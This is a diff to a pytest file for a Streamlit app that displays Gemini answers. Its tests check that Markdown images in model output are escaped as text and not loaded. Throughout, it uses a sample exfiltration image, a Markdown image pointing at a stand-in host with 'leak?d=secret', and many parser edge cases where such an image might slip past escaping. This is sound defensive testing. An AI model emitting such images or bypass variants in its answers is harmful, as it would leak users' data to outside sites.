@@ -8,6 +8,7 @@ Run from the project folder:
 import ipaddress
 import json
 import socket
+import textwrap
 from datetime import datetime, timedelta, timezone
 from pathlib import Path
 
@@ -22,6 +23,8 @@ UI = Path(__file__).parent.parent / "ui.py"
 
 # An image whose URL would carry data to another site as soon as the browser loads it
 LEAK = "![x](http://127.0.0.1:9999/leak?d=secret)"
+ESCAPED = LEAK.replace("![", "!\\[")  # Markdown shows this as text
+CODE_IMAGE = "![logo](logo.png)"  # an image in a code example, which is code
 
 
 def no_api(*args, **kwargs):  # the Knowledge Hub tab lists the pages on every run
@@ -39,6 +42,22 @@ def assert_no_images(at):
     bodies = [m.value for m in at.markdown]
     assert any("leak?d=secret" in body for body in bodies), "the image should still be shown, as text"
     assert not any("![" in body for body in bodies), "Markdown would load the image"
+
+
+def get_answer(at, monkeypatch, answer):
+    """Send a prompt, and get `answer` back from the API."""
+    monkeypatch.setattr(requests, "post", lambda url, json, timeout: reply(
+        {"text": answer, "request_id": "r1", "cache_status": "off", "cache_hit": None}
+    ))
+    [prompt] = [t for t in at.text_area if t.label == "Prompt"]
+    prompt.input("Explain this code")
+    [send] = [b for b in at.button if b.label == "Send"]
+    send.click().run()
+
+
+def shown(at):
+    """The Markdown the answer was shown as, as st.markdown sends it to the browser."""
+    return [m.value for m in at.markdown if "leak?d=secret" in m.value]
 
 
 @pytest.fixture(autouse=True)
@@ -94,27 +113,111 @@ def test_the_request_timeout_waits_for_the_servers_timeout(monkeypatch, gemini_t
     assert not at.exception
 
 
-@pytest.mark.parametrize("answer, code", [
-    (f"Done. {LEAK}\n\n```rust\nlet v = vec![1];\n```\n", ("let v = vec![1];", "rust")),
-    # Gemini indents a list item's code as far as the item's text, and only that indent is removed
-    (f"Done. {LEAK}\n\n*   Make a vector:\n\n    ```rust\n    fn main() {{\n        let v = vec![1];\n    }}\n    ```\n",
-     ("fn main() {\n    let v = vec![1];\n}", "rust")),
+# Answers shaped like Gemini's, with an image in the text and Rust's vec![1] in the code
+@pytest.mark.parametrize("answer", [
+    f"Done. {LEAK}\n\n```rust\nlet v = vec![1];\n```\n",
+    # Gemini indents a list item's code and text as far as the item's first line
+    f"Done. {LEAK}\n\n*   Make a vector:\n\n    ```rust\n    let v = vec![1];\n    ```\n\n"
+    f"    It holds one number.\n\n    Print it with **bold** {LEAK}\n\n*   Then run it.\n",
+    f"1.  Step one {LEAK}\n\n    *   Make a vector:\n\n        ```rust\n        let v = vec![1];\n        ```\n\n"
+    f"        Then **this** {LEAK}\n\n2.  Step two\n",
+    f"> Quoted {LEAK}\n>\n> ```rust\n> let v = vec![1];\n> ```\n",
+    f"Done. {LEAK}\n\n~~~rust\nlet v = vec![1];\n```\n~~~\n",
+    f"Done. {LEAK}\n\n````markdown\n```rust\nlet v = vec![1];\n```\n````\n\nAfter {LEAK}\n",
     # a fence 4 spaces deeper than the opening one is code, like the one in this README's list
-    (f"Done. {LEAK}\n\n```markdown\n1.  Add it:\n    ```rust\n    let v = vec![1];\n    ```\n```\n",
-     ("1.  Add it:\n    ```rust\n    let v = vec![1];\n    ```", "markdown")),
-], ids=["top-level", "in-a-list", "fence-in-the-code"])
-def test_answers_are_shown_without_loading_their_images(app, monkeypatch, answer, code):
-    monkeypatch.setattr(requests, "post", lambda url, json, timeout: reply(
-        {"text": answer, "request_id": "r1", "cache_status": "off", "cache_hit": None}
-    ))
-    [prompt] = [t for t in app.text_area if t.label == "Prompt"]
-    prompt.input("Explain this code")
-    [send] = [b for b in app.button if b.label == "Send"]
-    send.click().run()
+    f"Done. {LEAK}\n\n```markdown\n1.  Add it:\n    ```rust\n    let v = vec![1];\n    ```\n```\n",
+    f"Done. {LEAK}\n\n1.  ```rust\n    let v = vec![1];\n    ```\n\n2.  Then **this** {LEAK}\n\nThat's all {LEAK}\n",
+    # a code block that's never closed runs to the end of the answer, or of its list item
+    f"Done. {LEAK}\n\n```rust\nlet v = vec![1];\n",
+    f"*   Make a vector {LEAK}\n\n    ```rust\n    let v = vec![1];\n\n*   Then **this** {LEAK}\n",
+    f"-\t```rust\n\tlet v = vec![1];\n\t```\n\n{LEAK}\n",
+    f"Use `vec![1]` to make one.\n\nDone. {LEAK}\n",
+    f"Done. {LEAK}\n\n    let v = vec![1];\n",
+    f"```rust\nlet v = vec![1];\n```\n\nSee [the docs](https://doc.rust-lang.org/) {LEAK}\n",
+    f"See {LEAK} and {LEAK}\n",
+    # Streamlit removes the indent every line has, and the first line's
+    f"    Done. {LEAK}\n\n    ```rust\n    let v = vec![1];\n    ```\n",
+    f"   - a\n\n   ```\n{LEAK}\n   ```\n",
+    f"Done. {LEAK}\r\n\r\n```rust\r\nlet v = vec![1];\r\n```\r\n",
+], ids=["top-level", "in-a-list", "nested-list", "quote", "tildes", "longer-fence", "fence-in-the-code",
+        "fence-on-the-list-marker-line", "unclosed", "unclosed-in-a-list", "tab", "inline-code", "indented-code",
+        "link-after-the-code", "two-on-a-line", "indented", "first-line-indent", "crlf"])
+def test_answers_are_shown_without_loading_their_images(app, monkeypatch, answer):
+    get_answer(app, monkeypatch, answer)
 
-    assert_no_images(app)
-    # code is shown as it is, Rust's vec! included
-    assert [(c.value, c.language) for c in app.code] == [code]
+    # In one piece, so lists and quotes keep their code and text, and with the code as it is.
+    # Streamlit shows Markdown dedented and stripped.
+    assert shown(app) == [textwrap.dedent(answer).strip().replace(LEAK, ESCAPED)]
+    assert not app.code
+    assert not app.exception
+
+
+def test_reference_images_are_shown_as_text(app, monkeypatch):
+    url = "http://127.0.0.1:9999/leak?d=secret"
+    get_answer(app, monkeypatch, f"See ![a][r], ![b][] and ![r].\n\n[r]: {url}\n[b]: {url}\n")
+
+    assert shown(app) == [f"See !\\[a][r], !\\[b][] and !\\[r].\n\n[r]: {url}\n[b]: {url}"]
+    assert not app.exception
+
+
+# Where an `![` could start an image it is escaped, in code too: before a `](` with no blank
+# line between them, and anywhere in a text with a link definition ([label]: url)
+@pytest.mark.parametrize("answer", [
+    f"> Quoted {LEAK}\n>\n> ```rust\n> let v = vec![1];\n> ```\n>\n> After **bold** {LEAK}\n",
+    f"Use `vec![1]` {LEAK}\n",
+    f"Done. {LEAK}\n\n```markdown\nlet v = vec![1];\n{CODE_IMAGE}\n```\n",
+    # an image's text can go on over lines, but not over a blank line
+    "Done ![x\n](http://127.0.0.1:9999/leak?d=secret)\n",
+    "Done ![x\r\n](http://127.0.0.1:9999/leak?d=secret)\n",
+    "Done ![x\n\u00a0\n](http://127.0.0.1:9999/leak?d=secret)\n",  # a no-break space isn't blank
+    "Done ![x\n    >\n](http://127.0.0.1:9999/leak?d=secret)\n",  # this > is text, not a quote
+    # with [1] defined, ![1] is an image, wherever the definition is
+    "Use vec![1].\n\n[1]: http://127.0.0.1:9999/leak?d=secret\n",
+    "> [1]: http://127.0.0.1:9999/leak?d=secret\n\nUse vec![1].\n",
+], ids=["after-the-code-in-a-quote", "after-inline-code", "in-the-code", "over-lines", "over-crlf",
+        "over-a-no-break-space", "over-an-indented-quote-marker", "link-definition",
+        "link-definition-in-a-quote"])
+def test_code_is_escaped_too_where_an_image_could_start(app, monkeypatch, answer):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [textwrap.dedent(answer).strip().replace("![", "!\\[")]
+    assert not app.code
+    assert not app.exception
+
+
+# Markdown readers don't agree where the code is in these, so which `![` is escaped can't go
+# by where a reader finds code
+@pytest.mark.parametrize("answer", [
+    # a table doesn't go on in a line without the item's indent, as a paragraph does
+    f"- | a |\n  | - |\nlazy\n    ```\n    {LEAK}\n    ```\n",
+    f"| a |\n| - |\n2. x\n   ```\n{LEAK}\n   ```\n",  # after a table, a list can start at 2
+    f"> | a |\n> | - |\n> 2. x\n>    ```\n> {LEAK}\n>    ```\n",
+    f":::note\n```\n:::\n{LEAK}\n```\n",
+    f"- :::note\n  ```\n  :::\n  {LEAK}\n  ```\n",
+    f"- item\n::x\nlazy\n\n    ~~~\n  {LEAK}\n    ~~~\n",
+    f"$$\n```\n$$\n{LEAK}\n```\n",
+    f"> $$\n> ```\n> $$\n> {LEAK}\n> ```\n",
+    # Streamlit renames :material/ icons first, which makes this line HTML, up to the blank line
+    f"<a :material/ x>\n```\n\n{LEAK}\n```\n",
+    f"<a href=/x>\n```\nx\n\n```\n{LEAK}\n```\n",
+    # escaping can change what a line is: <!\[CDATA[ is text, so the list item goes on
+    f"- <![CDATA[ x ]]>\nlazy\n  ~~~\n{LEAK}\n  ~~~\n",
+    f"- <![CDATA[ x ]]>\nlazy\n  ~~~\n::x\n{LEAK}\n  ~~~\n",
+    f"[r]: http://127.0.0.1:9999/\n    {LEAK}\n",
+    f"[r]: http://127.0.0.1:9999/\n    x\n    {LEAK}\n",
+    f"1. [docs]: https://example.com/docs\nsee the docs\n   ~~~\n{LEAK}\n",
+    f"Run:\n\n    make\n\n2. ```\n   {LEAK}\n   ```\n",  # to Streamlit, a list can't start at 2 here
+    f"> Run this:\n>\n> ```\n    > \n> {LEAK}\n> ```\n",
+    f"\ufeff```\nx\n```\n{LEAK}\n",  # Streamlit skips a byte order mark
+], ids=["table-in-a-list", "list-after-a-table", "table-in-a-quote", "directive", "directive-in-a-list",
+        "leaf-directive", "math", "math-in-a-quote", "material-icon", "html", "cdata", "cdata-then-directive",
+        "after-a-link-definition", "two-lines-after-a-link-definition", "link-definition-in-a-list",
+        "list-after-indented-code", "indented-quote-marker", "byte-order-mark"])
+def test_images_are_escaped_where_streamlit_reads_code_differently(app, monkeypatch, answer):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [textwrap.dedent(answer).strip().replace("![", "!\\[")]
+    assert not app.code
     assert not app.exception
 
 
